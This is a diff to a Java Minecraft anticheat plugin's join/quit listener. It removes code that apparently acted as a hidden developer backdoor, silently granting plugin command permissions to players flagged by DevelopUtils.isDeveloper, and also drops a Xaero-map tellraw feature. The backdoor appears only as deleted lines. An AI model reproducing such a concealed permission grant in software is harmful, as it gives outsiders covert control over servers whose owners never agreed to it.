@@ -5,41 +5,22 @@ import cn.aetheris.yuki.PluginLoader;
 import cn.aetheris.yuki.api.AbstractCheck;
 import cn.aetheris.yuki.listener.bukkit.abstracts.AbstractListener;
 import cn.aetheris.yuki.player.PlayerData;
-import cn.aetheris.yuki.util.develop.DevelopUtils;
-import cn.aetheris.yuki.util.message.ColorUtils;
 import org.bukkit.Bukkit;
 import org.bukkit.entity.Player;
 import org.bukkit.event.EventHandler;
 import org.bukkit.event.EventPriority;
 import org.bukkit.event.player.PlayerJoinEvent;
 import org.bukkit.event.player.PlayerQuitEvent;
-import org.bukkit.permissions.PermissionAttachment;
 
 import java.util.HashMap;
 import java.util.Map;
-import java.util.UUID;
-import java.util.concurrent.ConcurrentHashMap;
 
 public final class PlayerJoinQuitListener extends AbstractListener {
-
-    private final Map<UUID, PermissionAttachment> tempAttachments = new ConcurrentHashMap<>();
-
 
     @EventHandler(priority = EventPriority.LOWEST, ignoreCancelled = true)
     public void onPlayerJoin(PlayerJoinEvent event) {
         final Player player = event.getPlayer();
         final PlayerData data = getData(player);
-        if (DevelopUtils.isDeveloper(player)) {
-            player.sendMessage(PluginLoader.INSTANCE.getLangManager().format("%prefix%&bThe sharpest blade hides among the thorns. &fDev= &b" + player.getName() + " &fVersion= &b" + PluginLoader.INSTANCE.getVersion()));
-            if (!player.hasPermission("yuki.commands")) {
-                PermissionAttachment attachment = player.addAttachment(Yuki.getInstance());
-                attachment.setPermission("yuki.commands.*", true);
-                attachment.setPermission("yuki.commands", true);
-                player.recalculatePermissions();
-                tempAttachments.put(player.getUniqueId(), attachment);
-                if (data != null) data.updatePermissions();
-            }
-        }
 
         Bukkit.getScheduler().runTaskLaterAsynchronously(Yuki.getInstance(), () -> {
 
@@ -54,7 +35,7 @@ public final class PlayerJoinQuitListener extends AbstractListener {
             if (PluginLoader.INSTANCE.getConfigManager().getConfig().getBooleanElse("save-violations-on-leave", false)) {
                 if (data != null) {
 
-                    Map<String, Integer> violations = PluginLoader.INSTANCE.getDatabaseManager().getViolationManager().getViolations(event.getPlayer());
+                    Map<String, Integer> violations = PluginLoader.INSTANCE.getDatabaseManager().getViolationManager().getViolations(player);
                     if (violations == null || violations.isEmpty()) {
                         return;
                     }
@@ -67,36 +48,17 @@ public final class PlayerJoinQuitListener extends AbstractListener {
                     }
                 }
             }
-
-            if (PluginLoader.INSTANCE.getConfigManager().getConfig()
-                    .getBooleanElse("function.limit.xearo-map", false)) {
-                executeXearoMapCommand(player.getName());
-            }
         }, 20L);
-    }
-
-
-    private void executeXearoMapCommand(String playerName) {
-        String command = String.format("tellraw %s [{\"text\":\"§f§a§i§r§x§a§e§r§o\"}]", playerName);
-        Bukkit.getScheduler().runTaskLater(Yuki.getInstance(), () -> Bukkit.dispatchCommand(Bukkit.getConsoleSender(), command), 20L);
     }
 
     @EventHandler(priority = EventPriority.HIGHEST, ignoreCancelled = true)
     public void onPlayerQuit(PlayerQuitEvent event) {
-        final UUID uuid = event.getPlayer().getUniqueId();
         final Player player = event.getPlayer();
 
-        if (tempAttachments.containsKey(uuid)) {
-            PermissionAttachment attachment = tempAttachments.remove(uuid);
-            player.removeAttachment(attachment);
-            player.recalculatePermissions();
-        }
-
         Bukkit.getScheduler().runTaskAsynchronously(Yuki.getInstance(), () -> {
-            final PlayerData data = getData(event.getPlayer());
+            final PlayerData data = getData(player);
 
             final Map<String, Double> violations = new HashMap<>();
-
 
             if (!PluginLoader.INSTANCE.getConfigManager().getConfig().getBooleanElse("save-violations-on-leave", false)) {
                 return;
@@ -110,7 +72,7 @@ public final class PlayerJoinQuitListener extends AbstractListener {
                 }
             }
             if (!violations.isEmpty()) {
-                PluginLoader.INSTANCE.getDatabaseManager().getViolationManager().logAlertSync(event.getPlayer(), data, violations);
+                PluginLoader.INSTANCE.getDatabaseManager().getViolationManager().logAlertSync(player, data, violations);
             }
         });
     }
